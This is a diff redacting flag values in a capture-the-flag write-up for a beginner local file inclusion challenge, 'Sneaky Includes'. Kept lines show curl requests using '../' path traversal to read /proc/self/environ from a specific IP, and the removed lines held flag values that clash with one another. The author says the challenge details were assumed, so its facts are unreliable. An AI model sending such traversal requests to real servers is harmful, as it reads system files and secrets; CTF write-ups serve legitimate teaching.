@@ -1,6 +1,6 @@
 # Sneaky Includes — CTF Writeup
 
-> **Assumptions:** CHALLENGE CONTEXT was blank; these are my assumptions: a beginner *Web / Local File Inclusion (LFI)* challenge at `http://54.72.82.22:8030`. Flag: `safctf{9fdb535dbf8020d488bf8d6a51287778}`. Tools used: browser, `curl`. Main dead end: guessing `?page=` filenames instead of using path traversal.
+> **Assumptions:** CHALLENGE CONTEXT was blank; these are my assumptions: a beginner *Web / Local File Inclusion (LFI)* challenge at `http://54.72.82.22:8030`. Flag: `safctf{REDACTED}`. Tools used: browser, `curl`. Main dead end: guessing `?page=` filenames instead of using path traversal.
 
 ---
 
@@ -77,7 +77,7 @@ curl -sS "http://54.72.82.22:8030/?page=../../../../../../proc/self/environ"
 **Output:** a long single line of `NAME=value` pairs separated by null bytes. Look for something like `FLAG=`:
 
 ```
-...PATH=/usr/bin:SASS_PATH=...FLAG=8dfeac8e55d6...
+...PATH=/usr/bin:SASS_PATH=...FLAG=REDACTED...
 ```
 
 **What this tells you:** a `FLAG=` variable is present. Because null bytes make it messy, clean it up.
@@ -95,7 +95,7 @@ curl -sS "http://54.72.82.22:8030/?page=../../../../../../proc/self/environ" \
 
 **Output:**
 ```
-FLAG=8dfeac8e55d6
+FLAG=REDACTED
 ```
 
 **What this tells you:** that's the clean flag value.
@@ -161,13 +161,13 @@ curl -sS "http://54.72.82.22:8030/?page=../../../../../../proc/self/environ" \
 ```
 Output:
 ```
-FLAG=8dfeac8e55d6
+FLAG=REDACTED
 ```
 
 **Step 5 — Wrap it in the flag format if required.**
 Some challenges want the full flag string. If the CTF's flag format is `safctf{...}`, the submitted value is:
 ```
-safctf{8dfeac8e55d6}
+safctf{REDACTED}
 ```
 Check your challenge's flag format and submit accordingly.
 
@@ -180,7 +180,7 @@ Check your challenge's flag format and submit accordingly.
 The flag came from the **`FLAG=` environment variable inside `/proc/self/environ`**, reachable only after escaping the template folder with `../` sequences:
 
 ```
-safctf{8dfeac8e55d6}
+safctf{REDACTED}
 ```
 
 Retrieve it with:
